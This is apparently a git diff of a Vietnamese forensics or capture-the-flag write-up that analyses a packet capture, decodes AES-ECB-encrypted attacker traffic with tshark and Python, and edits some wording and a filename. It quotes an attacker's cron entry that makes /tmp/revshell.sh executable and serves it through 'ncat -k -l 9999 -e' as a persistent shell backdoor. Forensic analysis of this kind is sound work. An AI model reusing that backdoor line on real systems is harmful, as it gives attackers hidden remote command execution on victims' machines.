@@ -26,7 +26,7 @@ Vì `KEY="$(printf "helloguysitsmehorsehorse" | md5sum | awk '{print $1}')"` (d�
 <img width="959" height="819" alt="image" src="https://github.com/user-attachments/assets/61437401-986e-4e0c-a55f-62cb5574d407" />
 
 Tại TCP stream 2, `* * * * * /usr/bin/chmod +x /tmp/revshell.sh && /usr/bin/ncat -k -l 9999 -e /tmp/revshell.sh > /dev/null 2>&1`, attacker thực thi lệnh
-trên để thiết lập và duy trì sự kết nối tới TCP port 9999 của máy nạn nhân, tự nhận các payload (input) từ attacker và gửi output trả về máy attacker một cách âm thầm.
+trên để thiết lập và duy trì sự kết nối tới TCP port 9999 của máy nạn nhân, tự nhận các payload (input) từ attacker và gửi output trả về máy attacker một cách âm thầm (input và output đã được mã hóa thông qua `revshell.sh`.
 
 ## Remote code execution
 
@@ -38,7 +38,7 @@ Chú ý đến TCP stream 9, xem attacker đã RCE lệnh gì
 
 Sử dụng `tshark` để capture payload tại mỗi TCP stream đã bị mã hóa, cùng với script để giải mã payload với thuật toán AES-ECB
 ```
-$ tshark -r capture.pcapng -Y "tcp.stream == 9 && ip.src == 10.0.2.2 && frame.number >= 66 && tcp.len > 0" -T fields -e tcp.payload | tr -d '[:space:]' > data2.txt
+$ tshark -r capture.pcapng -Y "tcp.stream == 9 && ip.src == 10.0.2.2 && frame.number >= 66 && tcp.len > 0" -T fields -e tcp.payload | tr -d '[:space:]' > encrypted_payload.txt
 ```
 
 ```python
